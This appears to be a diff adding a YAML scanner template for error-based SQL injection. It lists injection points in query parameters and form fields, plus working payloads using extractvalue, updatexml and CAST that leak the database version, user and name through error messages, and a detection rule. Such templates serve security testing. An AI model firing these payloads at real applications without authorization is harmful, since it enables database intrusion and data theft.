@@ -1,0 +1,44 @@
+id: sqli-error-based-leak
+vuln_class: sqli
+title: Error-based SQLi leaking data through a verbose DB error
+tech_signature:
+  surface:
+  - id
+  - search
+  - login
+  - filter
+  - sort
+  - page
+  backend:
+  - sql
+  - mysql
+  - mssql
+  - oracle
+  - postgres
+injection_points:
+- in: query-param
+  field: id|page|sort|filter
+- in: form-field
+  field: username|search|id
+payloads:
+- ''''
+- ''' AND extractvalue(1,concat(0x7e,(SELECT version())))-- -'
+- ''' AND updatexml(1,concat(0x7e,(SELECT user())),1)-- -'
+- ''' AND 1=CAST((SELECT current_database()) AS int)-- -'
+mutations:
+- url-encode
+- comment-variant
+oracle:
+  type: error-leak
+  signal: a database engine error surfaces in the response and carries injected/exfiltrated
+    data (version, user, or the leaked string after the ~ marker)
+  detect:
+    db_error_in_body: true
+    injected_value_in_error: true
+severity: high
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: payloadsallthethings
+  ref: SQL Injection/README.md
